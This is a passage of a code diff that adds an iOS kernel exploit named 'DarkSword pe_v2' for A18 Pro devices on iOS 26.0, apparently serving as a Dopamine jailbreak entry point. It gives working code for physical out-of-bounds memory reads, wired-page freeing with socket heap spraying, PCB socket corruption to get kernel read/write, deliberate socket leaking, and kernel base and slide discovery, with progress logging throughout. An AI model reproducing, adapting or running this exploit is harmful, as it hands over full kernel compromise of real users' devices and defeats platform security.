+        kr = mach_make_memory_entry_64(mach_task_self(), &memoryObjectSize,
+                                        searchMappingAddress, VM_PROT_DEFAULT,
+                                        &memoryObject, 0);
+        if (kr != KERN_SUCCESS) {
+            printf("[-] pe_v2: mach_make_memory_entry_64 failed\n");
+            FAILURE(0);
+        }
+
+        sockets_release_fast();
+        unsigned socketPortsCount = 0;
+        uint64_t maxSocketsCount = 0x5800;
+        uint64_t splitCount = 8;
+        mach_vm_address_t seenWiredPages[4096];
+        uint64_t seenWiredPageCount = 0;
+
+        bool success = false;
+        bool socketSprayStarved = false;
+        bool recycleMapping = false;
+        mach_vm_offset_t seekingOffset = 0;
+        uint64_t wiredPageLogCount = 0;
+        uint64_t freedWiredPagesThisMapping = 0;
+
+        while (seekingOffset + pcSize <= searchMappingSize) {
+            kr = physical_oob_read_mo(memoryObject, seekingOffset, OOB_SIZE,
+                                       OOB_OFFSET, readBuffer);
+            if (kr != KERN_SUCCESS) {
+                seekingOffset += PAGE_SIZE;
+                continue;
+            }
+
+            uint64_t firstQword = *(uint64_t *)readBuffer;
+
+            if (firstQword == wiredPageMarker) {
+                uint64_t wiredPage = *(uint64_t *)((uint8_t *)readBuffer + 0x8);
+                wiredPageLogCount++;
+                if (wiredPageLogCount <= 4 || (wiredPageLogCount % 16) == 0) {
+                    printf("[i] pe_v2: offset %#llx: wired page %#llx (seen=%llu)\n",
+                           seekingOffset, wiredPage, wiredPageLogCount);
+                }
+
+                bool dup = false;
+                for (uint64_t w = 0; w < seenWiredPageCount; w++) {
+                    if (seenWiredPages[w] == wiredPage) { dup = true; break; }
+                }
+                if (dup) { seekingOffset += PAGE_SIZE; continue; }
+                if (seenWiredPageCount < sizeof(seenWiredPages)/sizeof(seenWiredPages[0]))
+                    seenWiredPages[seenWiredPageCount++] = wiredPage;
+
+                if (freedWiredPagesThisMapping >= PE_V2_MAX_FREED_WIRED_PER_MAPPING) {
+                    printf("[-] pe_v2: freed %llu wired pages w/o hit; stopping\n",
+                           freedWiredPagesThisMapping);
+                    socketSprayStarved = true;
+                    break;
+                }
+
+                if (socketPortsCount == 0 && fastSocketPortsCount == 0 &&
+                    !preflight_socket_spray_fast()) {
+                    printf("[-] pe_v2: socket spray unavailable\n");
+                    socketSprayStarved = true;
+                    break;
+                }
+                if (fastSocketPortsCount >= maxSocketsCount) {
+                    printf("[+] pe_v2: socket limit reached\n");
+                    sockets_release_fast();
+                    socketPortsCount = 0;
+                    socketSprayStarved = true;
+                    break;
+                }
+
+                bool tracked = false;
+                uint64_t trackedIdx = 0;
+                for (uint64_t j = 0; j < wiredEntriesCount; j++) {
+                    if (wiredAddrs[j] == wiredPage) {
+                        trackedIdx = j;
+                        tracked = true;
+                        break;
+                    }
+                }
+                if (!tracked) { seekingOffset += PAGE_SIZE; continue; }
+
+                *(uint64_t *)wiredPage = 0;
+                *(uint64_t *)(wiredPage + 0x8) = 0;
+                kr = mach_vm_deallocate(mach_task_self(), wiredPage, wiredEntrySize);
+                if (kr != KERN_SUCCESS) { seekingOffset += PAGE_SIZE; continue; }
+                wiredAddrs[trackedIdx] = wiredAddrs[--wiredEntriesCount];
+                freedWiredPagesThisMapping++;
+
+                uint64_t socketsBeforePage = fastSocketPortsCount;
+                for (uint64_t sc = 0;
+                     sc < maxSocketsCount / splitCount &&
+                     fastSocketPortsCount < maxSocketsCount;
+                     sc++) {
+                    mach_port_t port = spray_socket_fast();
+                    if (port == (mach_port_t)-1) break;
+                }
+                uint64_t socketsAdded = fastSocketPortsCount - socketsBeforePage;
+                socketPortsCount = (unsigned)fastSocketPortsCount;
+                if (socketsAdded < PE_V2_MIN_NEW_SOCKETS_PER_PAGE) {
+                    printf("[-] pe_v2: only %llu sockets after free; stopping\n",
+                           socketsAdded);
+                    socketSprayStarved = true;
+                    sleep(1);
+                    break;
+                }
+
+                if (find_and_corrupt_socket(memoryObject, seekingOffset,
+                                             readBuffer, writeBuffer, nil,
+                                             true) == KERN_SUCCESS) {
+                    printf("[+] pe_v2: offset %#llx: Reallocated PCB page!\n",
+                           seekingOffset);
+                    success = true;
+                    break;
+                } else {
+                    if (socketPortsCount >= maxSocketsCount) {
+                        sockets_release_fast();
+                        socketPortsCount = 0;
+                        if (mappingRecycleCount >= PE_V2_MAX_MAPPING_RECYCLES) {
+                            socketSprayStarved = true;
+                            break;
+                        }
+                        mappingRecycleCount++;
+                        printf("[+] pe_v2: recycling mapping %llu/%llu\n",
+                               mappingRecycleCount,
+                               (uint64_t)PE_V2_MAX_MAPPING_RECYCLES);
+                        recycleMapping = true;
+                        break;
+                    }
+                    seekingOffset = 0;
+                }
+            } else if (find_and_corrupt_socket(memoryObject, seekingOffset,
+                                                readBuffer, writeBuffer, nil,
+                                                false) == KERN_SUCCESS) {
+                printf("[+] pe_v2: offset %#llx: Found PCB page!\n", seekingOffset);
+                success = true;
+                break;
+            } else {
+                seekingOffset += PAGE_SIZE;
+            }
+        }
+
+        mach_port_deallocate(mach_task_self(), memoryObject);
+        sockets_release_fast();
+        surface_munlock(searchMappingAddress, searchMappingSize);
+        mach_vm_deallocate(mach_task_self(), searchMappingAddress, searchMappingSize);
+
+        if (success) {
+            exploitSuccess = true;
+            break;
+        }
+        if (socketSprayStarved) break;
+        if (recycleMapping) {
+            sleep(PE_V2_RECYCLE_WAIT_SECONDS);
+            continue;
+        }
+    }
+
+    for (uint64_t i = 0; i < wiredEntriesCount; i++) {
+        mach_vm_deallocate(mach_task_self(), wiredAddrs[i], wiredEntrySize);
+        if (((i + 1) % WIRED_DEALLOC_PACE_EVERY) == 0)
+            usleep(WIRED_DEALLOC_PACE_US);
+    }
+    surface_munlock_all();
+    printf("[+] pe_v2: cleaned up %llu remaining wired pages\n", wiredEntriesCount);
+    free(wiredAddrs);
+    free(readBuffer);
+    free(writeBuffer);
+    fastSocketMode = false;
+
+    if (!exploitSuccess)
+        printf("[-] pe_v2: exiting without early krw\n");
+    return exploitSuccess;
+}
+
+// ===== Post-exploit: leak sockets forever =====
+
+static void krw_sockets_leak_forever(void) {
+    uint64_t controlSocketAddr =
+        early_kread64(controlSocketPcb + off_inpcb_inp_socket);
+    uint64_t rwSocketAddr =
+        early_kread64(rwSocketPcb + off_inpcb_inp_socket);
+
+    if (!controlSocketAddr || !rwSocketAddr) {
+        printf("[-] Couldn't find socket addresses\n");
+        return;
+    }
+
+    uint64_t controlSoCount =
+        early_kread64(controlSocketAddr + off_socket_so_usecount);
+    uint64_t rwSoCount =
+        early_kread64(rwSocketAddr + off_socket_so_usecount);
+    early_kwrite64(controlSocketAddr + off_socket_so_usecount,
+                   controlSoCount + 0x0000100100001001ULL);
+    early_kwrite64(rwSocketAddr + off_socket_so_usecount,
+                   rwSoCount + 0x0000100100001001ULL);
+
+    early_kwrite64(rwSocketPcb + off_inpcb_inp_depend6_inp6_chksum, 0);
+}
+
+// ===== Post-exploit: find kernel_base =====
+
+static int find_kernel_base(void) {
+    controlSocketPcb = early_kread64(rwSocketPcb + off_inpcb_inp_list_le_next);
+    uint64_t pcbinfo = early_kread64(controlSocketPcb + off_inpcb_inp_pcbinfo);
+    uint64_t ipi_zone = early_kread64(pcbinfo + off_inpcbinfo_ipi_zone);
+    uint64_t zv_name = early_kread64(ipi_zone + off_kalloc_type_view_kt_zv_zv_name);
+
+    printf("[+] controlSocketPcb: %#llx\n", controlSocketPcb);
+    printf("[+] pcbinfo:          %#llx\n", pcbinfo);
+    printf("[+] ipi_zone:         %#llx\n", ipi_zone);
+    printf("[+] zv_name:          %#llx\n", zv_name);
+
+    g_kernel_base = zv_name & 0xFFFFFFFFFFFFC000ULL;
+    printf("[+] searching for kernel Mach-O from %#llx...\n", g_kernel_base);
+
+    int searchIters = 0;
+    uint64_t fallbackExecuteBase = 0;
+    while (searchIters < 0x10000) {
+        uint64_t magic = early_kread64(g_kernel_base);
+        if (magic == 0x100000cfeedfacfULL) {
+            uint64_t cpuinfo = early_kread64(g_kernel_base + 8);
+            uint32_t fileType = (uint32_t)(cpuinfo >> 32);
+            printf("[+] candidate at %#llx: filetype=%u iter=%d\n",
+                   g_kernel_base, fileType, searchIters);
+            if (fileType == 0xC) {
+                printf("[+] found MH_FILESET at %#llx\n", g_kernel_base);
+                break;
+            }
+            if (fileType == 0x2 && fallbackExecuteBase == 0)
+                fallbackExecuteBase = g_kernel_base;
+        }
+        g_kernel_base -= PAGE_SIZE;
+        searchIters++;
+    }
+
+    if (searchIters >= 0x10000) {
+        if (fallbackExecuteBase != 0) {
+            g_kernel_base = fallbackExecuteBase;
+            printf("[+] no MH_FILESET, using MH_EXECUTE at %#llx\n", g_kernel_base);
+        } else {
+            printf("[-] kernel base search exhausted\n");
+            return -1;
+        }
+    }
+
+    if ((g_kernel_base >> 48) == 0xFFFE)
+        g_kernel_slide = g_kernel_base - 0xfffffe0007004000ULL;
+    else
+        g_kernel_slide = g_kernel_base - 0xfffffff007004000ULL;
+
+    printf("[+] kernel_base:  %#llx\n", g_kernel_base);
+    printf("[+] kernel_slide: %#llx\n", g_kernel_slide);
+
+    return 0;
+}
+
+// ================================================================
+// exploit_init — Dopamine kernel exploit entry point
+// ================================================================
+
+int exploit_init(const char *flavor) {
+    printf("============================================\n");
+    printf("[DS] DarkSword pe_v2 — A18 Pro kernel exploit\n");
+    printf("[DS] flavor=%s\n", flavor ? flavor : "(null)");
+    printf("[DS] Offsets: iOS 26.0 (xnu-11417)\n");
+    printf("[DS]   icmp6filt=%#llx chksum=%#llx socket=%#llx\n",
+           off_inpcb_inp_depend6_inp6_icmp6filt,
+           off_inpcb_inp_depend6_inp6_chksum,
+           off_inpcb_inp_socket);
+    printf("[DS]   so_usecount=%#llx pcbinfo=%#llx ipi_zone=%#llx\n",
+           off_socket_so_usecount, off_inpcb_inp_pcbinfo,
+           off_inpcbinfo_ipi_zone);
+    printf("============================================\n");
+
+    struct utsname u = {0};
+    uname(&u);
+    printf("[DS] machine=%s release=%s\n", u.machine, u.release);
+
+    int jmpval = setjmp(g_exploit_jmpbuf);
+    if (jmpval != 0) {
+        printf("[-] DarkSword: fatal error (code %d), cleaning up\n", jmpval);
+        kexploit_preflight_cleanup();
+        return -1;
+    }
+
+    init_globals();
+
+    printf("[DS] A18 Pro detected; settling allocator for 8s...\n");
+    sleep(8);
+
+    pe_init();
+    bool exploitReady = pe_v2();
+
+    printf("[+] highestSuccessIdx: %d\n", highestSuccessIdx);
+    printf("[+] successReadCount: %d\n", successReadCount);
+
+    goSync = 0;
+    raceSync = 1;
+    if (freeThreadCreated) {
+        pthread_join(freeThread, NULL);
+        freeThreadCreated = false;
+    }
+    if (writeFd >= 0) { close(writeFd); writeFd = -1; }
+    if (readFd >= 0)  { close(readFd);  readFd  = -1; }
+
+    if (!exploitReady) {
+        printf("[-] DarkSword: pe_v2 did not acquire early krw\n");
+        kexploit_preflight_cleanup();
+        return -1;
+    }
+
+    printf("[+] DarkSword: kernel r/w acquired!\n");
+
+    if (find_kernel_base() != 0) {
+        printf("[-] DarkSword: kernel base search failed\n");
+        kexploit_preflight_cleanup();
+        return -1;
+    }
+
+    uint64_t magic = early_kread64(g_kernel_base);
+    printf("[+] kernel magic: %#llx (expect 0x100000cfeedfacf)\n", magic);
+
+    krw_sockets_leak_forever();
+
+    printf("============================================\n");
+    printf("[DS] DarkSword SUCCESS\n");
+    printf("[DS] kernel_base  = %#llx\n", g_kernel_base);
+    printf("[DS] kernel_slide = %#llx\n", g_kernel_slide);
+    printf("[DS] control_pcb  = %#llx\n", controlSocketPcb);
+    printf("[DS] rw_pcb       = %#llx\n", rwSocketPcb);
+    printf("============================================\n");
+    fflush(stdout);
+
+    return 0;
+}
+
+int exploit_deinit(void) {
+    printf("[DS] exploit_deinit called\n");
     return 0;
 }
